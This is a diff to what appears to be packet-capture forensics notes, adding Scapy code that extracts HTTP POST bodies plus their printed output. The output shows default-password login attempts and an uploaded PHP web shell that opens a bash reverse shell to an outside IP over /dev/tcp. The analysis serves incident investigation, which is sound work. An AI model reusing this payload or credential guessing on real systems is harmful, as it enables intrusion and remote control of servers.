@@ -83656,3 +83656,15 @@ $ grep "/admin/" temp.tmp
 CSU1@MP26AC3G MINGW64 ~/Downloads
 $
 '''
+
+for packet in packets:
+    if packet.haslayer(HTTPRequest) and packet[HTTPRequest].Method == b'POST':
+        print(strftime("%Y-%m-%d %H:%M:%S", gmtime(float(packet.time))), raw(packet[Raw]))
+
+r'''
+2024-03-15 12:13:04 b'username=admin&password=admin'
+2024-03-15 12:13:51 b'username=admin&password=changeme'
+2024-03-15 12:13:55 b'username=default&password=default'
+2024-03-15 12:17:35 b'username=admin&password=admin123%21'
+2024-03-15 12:24:18 b'-----------------------------356779360015075940041229236053\r\nContent-Disposition: form-data; name="fileToUpload"; filename="NVri2vhp.php"\r\nContent-Type: application/x-php\r\n\r\n<?php exec("/bin/bash -c \'bash -i >& /dev/tcp/"111.224.250.131"/443 0>&1\'");?>\n\r\n-----------------------------356779360015075940041229236053\r\nContent-Disposition: form-data; name="submit"\r\n\r\nUpload File\r\n-----------------------------356779360015075940041229236053--\r\n'
+'''
